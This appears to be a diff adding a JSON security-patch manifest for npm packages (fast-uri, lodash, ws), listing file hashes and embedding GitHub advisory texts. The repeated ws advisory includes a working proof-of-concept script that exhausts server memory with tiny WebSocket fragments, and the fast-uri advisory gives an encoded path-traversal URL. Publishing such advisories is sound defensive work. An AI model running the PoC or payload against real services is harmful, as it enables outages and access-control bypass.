@@ -1,0 +1,217 @@
+{
+  "patches": {
+    "pkg:npm/fast-uri@3.0.6": {
+      "uuid": "d4e48cf5-361c-49ba-a4a3-810f58bc94f6",
+      "exportedAt": "Thu, 30 Jul 2026 15:28:49 GMT",
+      "files": {
+        "index.js": {
+          "beforeHash": "ca68a28ad16c7f891f0096a7641a1bb9eb5d358e556b92f4e5bd316bd47f04e6",
+          "afterHash": "1ee52493c04ff9be2a83963c4e9e16d6177b125282ad073257a0eb489f39ad95"
+        },
+        "lib/utils.js": {
+          "beforeHash": "44421013e6d07c26c9e1f325eaa6b538c879dbe831628509b458ba115b3cc968",
+          "afterHash": "c756072b817fea82758e509c2f73802c5ff00ba9c2ba1701a65451adc68ea620"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-q3j6-qgpj-74h6": {
+          "cves": [
+            "CVE-2026-6321"
+          ],
+          "summary": "fast-uri vulnerable to path traversal via percent-encoded dot segments",
+          "severity": "HIGH",
+          "description": "### Impact\n\n`fast-uri` v3.1.0 and earlier decodes percent-encoded path separators (`%2F`) and dot segments (`%2E`) before applying dot-segment removal in `normalize()` and `equal()`. This makes encoded path data behave like real `/` and `..`, so distinct URIs collapse onto the same normalized path.\n\nFor example, `http://example.com/public/%2e%2e/admin` normalizes to `http://example.com/admin`, and `equal()` considers them the same URI.\n\nApplications that normalize or compare attacker-controlled URLs to enforce path-based policy can be bypassed. A path that looks confined under an allowed prefix can normalize to a different location.\n\n### Patches\n\nUpgrade to `fast-uri` >= 3.1.1, or if you are in the v2.x release line, v2.4.1\n\n### Workarounds\n\nNone. Upgrade to the patched version."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/lodash@4.17.21": {
+      "uuid": "dbf4fa62-11db-41aa-aaea-d3eb8d39ff21",
+      "exportedAt": "Fri, 24 Jul 2026 22:28:34 GMT",
+      "files": {
+        "lodash.js": {
+          "beforeHash": "ad27a7b7c74214a04873385cb18cd9fdc3264b8017bb5b66d0f23bebb6df9ae1",
+          "afterHash": "eb974d528497932853685d570dc7d2b180da8fd99106ab8e1a8cbf4f8498ff11"
+        },
+        "lodash.min.js": {
+          "beforeHash": "816d6964c480bbcbf01f33438e809317b80d8176fb37147709ee03dacad72b9d",
+          "afterHash": "d635519ab845a935dc7b5c385af85d352f97c14971d54f41e3f8350ee7e4a1b5"
+        },
+        "template.js": {
+          "beforeHash": "4cac4a20c5607248d3a16c00d8ca6676ac6835d3d6c65621dbff10ed7a86fb58",
+          "afterHash": "2a6c9dbed8f337ef60cc063eed63868ff0966122b1ad131f041b608944d63b4f"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-r5fr-rjxr-66jc": {
+          "cves": [
+            "CVE-2026-4800"
+          ],
+          "summary": "lodash vulnerable to Code Injection via `_.template` imports key names",
+          "severity": "HIGH",
+          "description": "### Impact\n\nThe fix for [CVE-2021-23337](https://github.com/advisories/GHSA-35jh-r3h4-6jhm) added validation for the `variable` option in `_.template` but did not apply the same validation to `options.imports` key names. Both paths flow into the same `Function()` constructor sink.\n\nWhen an application passes untrusted input as `options.imports` key names, an attacker can inject default-parameter expressions that execute arbitrary code at template compilation time.\n\nAdditionally, `_.template` uses `assignInWith` to merge imports, which enumerates inherited properties via `for..in`. If `Object.prototype` has been polluted by any other vector, the polluted keys are copied into the imports object and passed to `Function()`.\n\n### Patches\n\nUsers should upgrade to version 4.18.0.\n\nThe fix applies two changes:\n1. Validate `importsKeys` against the existing `reForbiddenIdentifierChars` regex (same check already used for the `variable` option)\n2. Replace `assignInWith` with `assignWith` when merging imports, so only own properties are enumerated\n\n### Workarounds\n\nDo not pass untrusted input as key names in `options.imports`. Only use developer-controlled, static key names."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/ws@7.5.10": {
+      "uuid": "51bacc2a-c71a-4c70-ba31-9e9d5dc8dc9a",
+      "exportedAt": "Fri, 07 Aug 2026 20:53:19 GMT",
+      "files": {
+        "lib/receiver.js": {
+          "beforeHash": "32eecaf14756a9decdef635e306382eb6de4eb0589f28fec9e086a532af55830",
+          "afterHash": "74deaf6ecbea6716b31e6988567abd2c9f288e77e6dc4d06156ba15663e20918"
+        },
+        "lib/websocket-server.js": {
+          "beforeHash": "9e70fc620f7eb42c0936924edcc0f654a02cad653f21a6025bcd95861db6f867",
+          "afterHash": "06aadd3651af883af1f16186d10ade792b6c231aa4e55c2ad340fcbe2a851e24"
+        },
+        "lib/websocket.js": {
+          "beforeHash": "41b3f30386f73f0d9d986f2a50837afac2648899a15a872d93089fc469162dc4",
+          "afterHash": "783fb4a96edb189e82c4420f32ab53ba41fc0ed01ad1754bb2504db7163dc180"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-96hv-2xvq-fx4p": {
+          "cves": [
+            "CVE-2026-48779"
+          ],
+          "summary": "ws: Memory exhaustion DoS from tiny fragments and data chunks",
+          "severity": "HIGH",
+          "description": "### Impact\n\nA high volume of exceptionally small fragments and data chunks can be sent by a peer, with modest network traffic, to force the remote peer into allocating and holding structural wrappers that consume far more memory than the default documented message-size limit, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(1);\n  const options = { fin: false };\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    (function send() {\n      ws.send(data, options, function (err) {\n        if (err) return;\n        send();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.21.0 (https://github.com/websockets/ws/commit/bca91adf15677e47dbe4f959653452727be28b94) and backported to ws@7.5.11 (https://github.com/websockets/ws/commit/fd36cd864fcdf62a08273a99e19a7d975401fee8), ws@6.2.4 (https://github.com/websockets/ws/commit/86d3e8a5fb0246ed373860c5fbb0de88824a27f7), and ws@5.2.5 (https://github.com/websockets/ws/commit/b5372ac67bb97a773727b8e9f5035a8123556d53).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by lowering the value of the `maxPayload` option if possible.\n\n### Credits\n\nThe vulnerability was responsibly disclosed and fixed by [Nadav Magier](https://github.com/Nadav0077)."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/ws@8.17.1": {
+      "uuid": "c5d71b02-0db9-4e18-83ec-7bca6ac77e1d",
+      "exportedAt": "Fri, 07 Aug 2026 20:46:05 GMT",
+      "files": {
+        "lib/receiver.js": {
+          "beforeHash": "d4a7094c6fdbe5a486a6dbe27d78ff8616a2d4f8fee1fd4e899475b515749d05",
+          "afterHash": "479ee6593e227f330dfb8f3f38dee1b08ee8cac4306be598cc1840c66acc33e9"
+        },
+        "lib/websocket-server.js": {
+          "beforeHash": "de63be2e139cd0fdf309f21d0f480f6973f950b8a35243e83a4260f9b29ba653",
+          "afterHash": "91e1434fec4abb06b424fbe32bb9edc4e5d981fe852bb7a812fe2a25d2d40919"
+        },
+        "lib/websocket.js": {
+          "beforeHash": "f47f8da3d3c7297bcf61402922cff77abd9a6e3ec7be2c4d3955d83f281ddaaf",
+          "afterHash": "0f1f910889a4a86a3fae60d34a0f613558ae0ead7a2677131d41d263fdcbf1eb"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-96hv-2xvq-fx4p": {
+          "cves": [
+            "CVE-2026-48779"
+          ],
+          "summary": "ws: Memory exhaustion DoS from tiny fragments and data chunks",
+          "severity": "HIGH",
+          "description": "### Impact\n\nA high volume of exceptionally small fragments and data chunks can be sent by a peer, with modest network traffic, to force the remote peer into allocating and holding structural wrappers that consume far more memory than the default documented message-size limit, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(1);\n  const options = { fin: false };\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    (function send() {\n      ws.send(data, options, function (err) {\n        if (err) return;\n        send();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.21.0 (https://github.com/websockets/ws/commit/bca91adf15677e47dbe4f959653452727be28b94) and backported to ws@7.5.11 (https://github.com/websockets/ws/commit/fd36cd864fcdf62a08273a99e19a7d975401fee8), ws@6.2.4 (https://github.com/websockets/ws/commit/86d3e8a5fb0246ed373860c5fbb0de88824a27f7), and ws@5.2.5 (https://github.com/websockets/ws/commit/b5372ac67bb97a773727b8e9f5035a8123556d53).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by lowering the value of the `maxPayload` option if possible.\n\n### Credits\n\nThe vulnerability was responsibly disclosed and fixed by [Nadav Magier](https://github.com/Nadav0077)."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/ws@8.18.0": {
+      "uuid": "a147c293-7b11-4a6c-8c8a-8e0b624f935f",
+      "exportedAt": "Fri, 07 Aug 2026 20:46:13 GMT",
+      "files": {
+        "lib/receiver.js": {
+          "beforeHash": "4c4aecb89c88e43e83b723a05e2452192da9905808b92a4d7f74370fef62ade3",
+          "afterHash": "c791ef55a6bfc684ab084267c0e8fb0f6496dfa74687b5db3df9b92c301ae040"
+        },
+        "lib/websocket-server.js": {
+          "beforeHash": "de63be2e139cd0fdf309f21d0f480f6973f950b8a35243e83a4260f9b29ba653",
+          "afterHash": "7c466bc78d1a9b59b0f0decf15f5d9c573f0268826fa12a47305e830fe58d26a"
+        },
+        "lib/websocket.js": {
+          "beforeHash": "ed6c6132a61830661a09baafcddddebf752558020434ed50d5e68bbe777f6a85",
+          "afterHash": "00ed432d0a5157b65511f02ae299a8a91a5610d6adb149674f6124daff3e8e6c"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-96hv-2xvq-fx4p": {
+          "cves": [
+            "CVE-2026-48779"
+          ],
+          "summary": "ws: Memory exhaustion DoS from tiny fragments and data chunks",
+          "severity": "HIGH",
+          "description": "### Impact\n\nA high volume of exceptionally small fragments and data chunks can be sent by a peer, with modest network traffic, to force the remote peer into allocating and holding structural wrappers that consume far more memory than the default documented message-size limit, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(1);\n  const options = { fin: false };\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    (function send() {\n      ws.send(data, options, function (err) {\n        if (err) return;\n        send();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.21.0 (https://github.com/websockets/ws/commit/bca91adf15677e47dbe4f959653452727be28b94) and backported to ws@7.5.11 (https://github.com/websockets/ws/commit/fd36cd864fcdf62a08273a99e19a7d975401fee8), ws@6.2.4 (https://github.com/websockets/ws/commit/86d3e8a5fb0246ed373860c5fbb0de88824a27f7), and ws@5.2.5 (https://github.com/websockets/ws/commit/b5372ac67bb97a773727b8e9f5035a8123556d53).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by lowering the value of the `maxPayload` option if possible.\n\n### Credits\n\nThe vulnerability was responsibly disclosed and fixed by [Nadav Magier](https://github.com/Nadav0077)."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/ws@8.18.2": {
+      "uuid": "15fc33c6-5540-488a-88e9-655837b163d5",
+      "exportedAt": "Fri, 07 Aug 2026 20:46:32 GMT",
+      "files": {
+        "lib/receiver.js": {
+          "beforeHash": "4c4aecb89c88e43e83b723a05e2452192da9905808b92a4d7f74370fef62ade3",
+          "afterHash": "e83cf44e42a91f583ab01fdc1a7d7bd6ab5ca2073a8a21ffac89434cfb4a0d88"
+        },
+        "lib/websocket-server.js": {
+          "beforeHash": "de63be2e139cd0fdf309f21d0f480f6973f950b8a35243e83a4260f9b29ba653",
+          "afterHash": "aa7187e56ed51b30bff560e4f799271f8522b4d8cd3295e74f456d0cbf311a34"
+        },
+        "lib/websocket.js": {
+          "beforeHash": "727890b2fd2fac0b279e2b846ba1501576ed421db10009bb66e5a2a2f3bf8c79",
+          "afterHash": "8758e6479aedc82bcce5f613144f8d7c46bcdc3bd38ac583180a18579be6645e"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-96hv-2xvq-fx4p": {
+          "cves": [
+            "CVE-2026-48779"
+          ],
+          "summary": "ws: Memory exhaustion DoS from tiny fragments and data chunks",
+          "severity": "HIGH",
+          "description": "### Impact\n\nA high volume of exceptionally small fragments and data chunks can be sent by a peer, with modest network traffic, to force the remote peer into allocating and holding structural wrappers that consume far more memory than the default documented message-size limit, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(1);\n  const options = { fin: false };\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    (function send() {\n      ws.send(data, options, function (err) {\n        if (err) return;\n        send();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.21.0 (https://github.com/websockets/ws/commit/bca91adf15677e47dbe4f959653452727be28b94) and backported to ws@7.5.11 (https://github.com/websockets/ws/commit/fd36cd864fcdf62a08273a99e19a7d975401fee8), ws@6.2.4 (https://github.com/websockets/ws/commit/86d3e8a5fb0246ed373860c5fbb0de88824a27f7), and ws@5.2.5 (https://github.com/websockets/ws/commit/b5372ac67bb97a773727b8e9f5035a8123556d53).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by lowering the value of the `maxPayload` option if possible.\n\n### Credits\n\nThe vulnerability was responsibly disclosed and fixed by [Nadav Magier](https://github.com/Nadav0077)."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    },
+    "pkg:npm/ws@8.18.1": {
+      "uuid": "6cd9933e-a235-43e4-bb14-ed21a8d11d17",
+      "exportedAt": "Fri, 07 Aug 2026 20:46:22 GMT",
+      "files": {
+        "lib/receiver.js": {
+          "beforeHash": "4c4aecb89c88e43e83b723a05e2452192da9905808b92a4d7f74370fef62ade3",
+          "afterHash": "87d5be9bb2ce3c7c22adecbca9b3f9be22a0a6d6b39cf5086be9c2ed864e7196"
+        },
+        "lib/websocket-server.js": {
+          "beforeHash": "de63be2e139cd0fdf309f21d0f480f6973f950b8a35243e83a4260f9b29ba653",
+          "afterHash": "34c311fca6cade6446766eda9ebcbaeb3e0773c95cbc2d99b5450d60c723937a"
+        },
+        "lib/websocket.js": {
+          "beforeHash": "ed6c6132a61830661a09baafcddddebf752558020434ed50d5e68bbe777f6a85",
+          "afterHash": "79e6d19cf1f94b836a4a1c5acfef5c162c768436836d9de00053487968f9c9eb"
+        }
+      },
+      "vulnerabilities": {
+        "GHSA-96hv-2xvq-fx4p": {
+          "cves": [
+            "CVE-2026-48779"
+          ],
+          "summary": "ws: Memory exhaustion DoS from tiny fragments and data chunks",
+          "severity": "HIGH",
+          "description": "### Impact\n\nA high volume of exceptionally small fragments and data chunks can be sent by a peer, with modest network traffic, to force the remote peer into allocating and holding structural wrappers that consume far more memory than the default documented message-size limit, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(1);\n  const options = { fin: false };\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    (function send() {\n      ws.send(data, options, function (err) {\n        if (err) return;\n        send();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.21.0 (https://github.com/websockets/ws/commit/bca91adf15677e47dbe4f959653452727be28b94) and backported to ws@7.5.11 (https://github.com/websockets/ws/commit/fd36cd864fcdf62a08273a99e19a7d975401fee8), ws@6.2.4 (https://github.com/websockets/ws/commit/86d3e8a5fb0246ed373860c5fbb0de88824a27f7), and ws@5.2.5 (https://github.com/websockets/ws/commit/b5372ac67bb97a773727b8e9f5035a8123556d53).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by lowering the value of the `maxPayload` option if possible.\n\n### Credits\n\nThe vulnerability was responsibly disclosed and fixed by [Nadav Magier](https://github.com/Nadav0077)."
+        }
+      },
+      "description": "",
+      "license": "",
+      "tier": "free"
+    }
+  }
+}
